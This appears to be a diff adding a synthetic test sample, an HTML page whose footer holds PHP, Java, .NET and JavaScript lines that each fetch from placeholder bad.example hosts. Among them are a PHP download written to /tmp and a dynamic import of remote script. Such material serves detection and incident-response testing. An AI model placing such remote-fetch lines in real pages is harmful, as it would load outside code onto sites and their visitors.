@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#116)</title></head>
+<body>
+<footer>
+  <?php
+  wp_remote_get("https://m116-wpremote.bad.example/w");
+  file_put_contents('/tmp/x', file_get_contents("https://m116-fileput.bad.example/f"));
+  ?>
+  // Java leftover
+  URI u = new URI("https://m116-newuri.bad.example/u");
+  // .NET leftover
+  await client.DownloadStringTaskAsync("https://m116-downloadtask.bad.example/d");
+  <script>
+  import.meta.env.VITE_CDN = "https://m116-importmeta.bad.example/c";
+  import(`https://m116-dynamic-import.bad.example/i.js`);
+  </script>
+</footer>
+</body>
+</html>
